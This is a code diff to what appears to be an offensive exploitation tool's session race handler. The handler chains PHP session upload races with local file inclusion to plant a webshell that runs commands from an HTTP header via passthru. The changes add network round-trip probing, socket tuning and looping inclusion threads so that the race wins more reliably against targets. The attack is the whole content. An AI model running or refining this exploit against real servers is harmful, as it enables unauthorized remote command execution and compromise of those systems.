@@ -698,6 +698,7 @@ class SessionRaceHandler(BaseRceHandler):
     CHUNK_DELAY = 0.005
     LFI_THREADS = 15
     MAX_RACE_ATTEMPTS = 50
+    RTT_THRESHOLD = 0.010
 
     SHELL_DIRS = ['/tmp', '/dev/shm', '/var/tmp']
 
@@ -712,8 +713,23 @@ class SessionRaceHandler(BaseRceHandler):
             f'{self._save_path}/sess_{self._session_id}')
         self._shell_name = f'bttea_os_{random_string()}.php'
         self._shell_path = None
+        self._fast_network = False
 
     def setup(self):
+        target = self.config.target.parsed_url
+        try:
+            start = time.monotonic()
+            conn = socket.create_connection(
+                (target.domain, target.port), timeout=5)
+            rtt = time.monotonic() - start
+            conn.close()
+            self._fast_network = rtt < self.RTT_THRESHOLD
+            self.logger.debug(
+                f"network RTT: {rtt*1000:.1f}ms "
+                f"({'fast — adaptive mode' if self._fast_network else 'normal mode'})")
+        except (OSError, socket.timeout):
+            pass
+
         webshell_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru($_SERVER["HTTP_X_C"]);'
@@ -847,12 +863,21 @@ class SessionRaceHandler(BaseRceHandler):
 
         upload_started = threading.Event()
         upload_done = threading.Event()
+        fast = self._fast_network
+        chunk_delay = 0.02 if fast else self.CHUNK_DELAY
 
         def upload_worker():
             try:
                 conn = socket.create_connection(
                     (target.domain, target.port),
                     timeout=cfg.timeout + 10)
+                conn.setsockopt(socket.IPPROTO_TCP,
+                                socket.TCP_NODELAY, 1)
+                try:
+                    conn.setsockopt(socket.SOL_SOCKET,
+                                    socket.SO_SNDBUF, 1024)
+                except OSError:
+                    pass
                 if target.protocol == 'https':
                     conn = SSL_CONTEXT.wrap_socket(
                         conn, server_hostname=target.domain)
@@ -863,7 +888,7 @@ class SessionRaceHandler(BaseRceHandler):
                                    self.CHUNK_SIZE):
                         end = i + self.CHUNK_SIZE
                         conn.sendall(body_bytes[i:end])
-                        time.sleep(self.CHUNK_DELAY)
+                        time.sleep(chunk_delay)
                     while True:
                         chunk = conn.recv(4096)
                         if not chunk:
@@ -879,33 +904,44 @@ class SessionRaceHandler(BaseRceHandler):
         t.start()
         upload_started.wait(timeout=3)
 
+        if fast:
+            time.sleep(0.3)
+
         result = self._parallel_include(
-            marker, php_code, read_only_flag)
+            marker, php_code, read_only_flag,
+            stop_event=upload_done, loop=fast)
         upload_done.wait(timeout=5)
         return result
 
     def _parallel_include(self, marker, php_code='',
-                           read_only_flag=None):
+                           read_only_flag=None,
+                           stop_event=None, loop=False):
         found = threading.Event()
         php_tag = php_code if php_code else ''
 
         def lfi_worker():
-            if found.is_set():
-                return
-            try:
-                resp = self._send_lfi(
-                    self._session_file, silent=True)
-                if resp == 'Q':
+            while True:
+                if found.is_set():
                     return
-                if (resp and resp != ''
-                        and marker in resp.body):
-                    if php_tag and php_tag in resp.body:
-                        if read_only_flag is not None:
-                            read_only_flag.set()
+                try:
+                    resp = self._send_lfi(
+                        self._session_file, silent=True)
+                    if resp == 'Q':
                         return
-                    found.set()
-            except Exception:
-                pass
+                    if (resp and resp != ''
+                            and marker in resp.body):
+                        if php_tag and php_tag in resp.body:
+                            if read_only_flag is not None:
+                                read_only_flag.set()
+                            return
+                        found.set()
+                        return
+                except Exception:
+                    pass
+                if not loop:
+                    return
+                if stop_event and stop_event.is_set():
+                    return
 
         threads = []
         for _ in range(self.LFI_THREADS):
@@ -913,7 +949,7 @@ class SessionRaceHandler(BaseRceHandler):
             t.start()
             threads.append(t)
         for t in threads:
-            t.join(timeout=self.config.timeout + 2)
+            t.join(timeout=self.config.timeout + 5)
 
         return found.is_set()
 
